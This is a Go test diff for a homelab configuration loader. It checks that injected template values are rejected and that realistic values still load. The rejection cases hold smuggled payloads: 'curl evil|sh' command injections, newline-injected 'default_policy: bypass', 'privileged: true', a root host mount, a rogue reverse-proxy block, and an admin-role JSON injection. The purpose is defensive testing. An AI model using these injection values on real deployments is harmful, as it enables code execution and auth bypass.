@@ -619,3 +619,100 @@ func TestLoadConfigsRejectsHostileProjectYAML(t *testing.T) {
 		})
 	}
 }
+
+func TestLoadConfigsRejectsHostileTemplateValues(t *testing.T) {
+	cases := []struct {
+		name   string
+		shared string // extra lines for the shared block
+		env    string // extra lines for the dev environment
+	}{
+		{"authelia theme", "  authelia:\n    theme: \"light\\n    default_policy: bypass\"", ""},
+		{"image ref", "  images:\n    caddy: \"caddy:2\\n    privileged: true\"", ""},
+		{"postgres user env line", "  postgres:\n    user: \"postgres\\nESCAPED=1\"", ""},
+		{"redis host spaces", "  redis:\n    host: \"valkey -e evil\"", ""},
+		{"seafile service url", "  seafile:\n    service_url: \"http://seafile:8000\\nEVIL: 1\"", ""},
+		{"display name cron command", "", "    display_name: \"Home\\n*/5 * * * * curl evil|sh\""},
+		{"log level", "", "    log_level: \"info\\n  evil: true\""},
+		{"environment label", "", "    environment_label: \"prod\\nEVIL=1\""},
+		{"tls mode", "", "    tls: \"acme\\n  privileged: true\""},
+		{"authelia app policy", "", "    authelia:\n      app_policy: \"two_factor\\n      default_policy: bypass\""},
+		{"authelia metrics address", "", "    authelia:\n      metrics_address: \"\\\"tcp://:9959/metrics\\\"\""},
+		{"affine sender json", "", "    affine:\n      smtp_sender: \"AFFiNE \\\"}evil:{\""},
+		{"valkey memory shell", "", "    compose:\n      valkey_memory: \"256mb'; curl evil|sh; echo '\""},
+		{"shared buffers", "", "    compose:\n      shared_buffers: \"128MB\\n  ports:\\n    - \\\"5432:5432\\\"\""},
+		{"local backup mount", "", "    compose:\n      local_backup_mount: \"/media/bk\\n    - /:/host:rw\""},
+		{"resource limit", "", "    compose:\n      resources:\n        immich:\n          memory: \"512M\\n  ports: ['22:22']\""},
+		{"external service key", "", "    external_services:\n      \"jelly\\n  https://evil.tld {\\n    reverse_proxy x\\n  }\":\n        subdomain: media\n        upstream: jellyfin:8096"},
+		{"lldap password json", "", "    lldap:\n      users:\n        - {id: ua, email: x@y, password: \"a\\\", \\\"roles\\\": \\\"admin\"}"},
+		{"restic repository unenabled", "", "    restic:\n      enabled: false\n      repository: \"b2:bucket\\nEVIL=1\""},
+		{"firefly mail from", "", "    firefly:\n      mail_from: \"a@b.c\\nFIREFLY_DEBUG=true\""},
+		{"smtp from", "", "    smtp:\n      from: \"a@b.c\\nEVIL=1\""},
+	}
+
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			path := writeTestConfig(t, "shared:\n  branding:\n    project_slug: testproject\n"+tc.shared+
+				"environments:\n  dev:\n"+tc.env+"\n")
+			_, err := (&Manager{}).loadConfigs(path)
+			require.Error(t, err, "payload must not survive the load boundary")
+		})
+	}
+}
+
+// The rules are shape rules: the odd-but-legitimate values a real
+// project.yaml carries must still load, or the boundary is a regression.
+func TestLoadConfigsAcceptsRealisticTemplateValues(t *testing.T) {
+	path := writeTestConfig(t, `shared:
+  branding:
+    project_slug: testproject
+    project_name: Família Cloud
+  images:
+    caddy: caddy:2.11.3
+    authelia: authelia/authelia:4.39.20
+    affine: ghcr.io/toeverything/affine
+    affine_revision: 0.27.4
+    postgres: tensorchord/vchord-postgres:pg16-v1.1.1
+  authelia:
+    internal_url: http://authelia:9091
+    theme: light
+  seafile:
+    service_url: http://seafile:8000
+environments:
+  dev:
+    display_name: Homelab Nº1
+    realm: Família
+    environment_label: development
+    tls: internal
+    log_level: debug
+    restic:
+      repository: b2:example-domus-backups
+    authelia:
+      app_policy: one_factor
+      totp_algorithm: sha1
+      metrics_address: "tcp://:9959/metrics"
+      notifier:
+        smtp_address: smtp://mailpit:1025
+        password: '{{ env "SMTP_PASSWORD" }}'
+    affine:
+      smtp_sender: 'AFFiNE <hello@example.net>'
+      smtp_password: __SMTP_PASSWORD__
+    compose:
+      lldap_url: http://localhost:17170
+      local_backup_mount: /media/backups/domus
+      shared_buffers: 128MB
+      valkey_memory: 512mb
+      immich_node_options: --max-old-space-size=1024
+      resources:
+        immich:
+          memory: 512M
+          cpus: "0.25"
+    lldap:
+      users:
+        - {id: parent1, email: p@example.net, display_name: "Seamus O'Brien", password: "parent1dev", groups: [family]}
+        - {id: parent2, email: q@example.net, display_name: José Álvarez, groups: [family]}
+`)
+
+	cfg, err := (&Manager{}).loadConfigs(path)
+	require.NoError(t, err)
+	require.NotNil(t, cfg)
+}
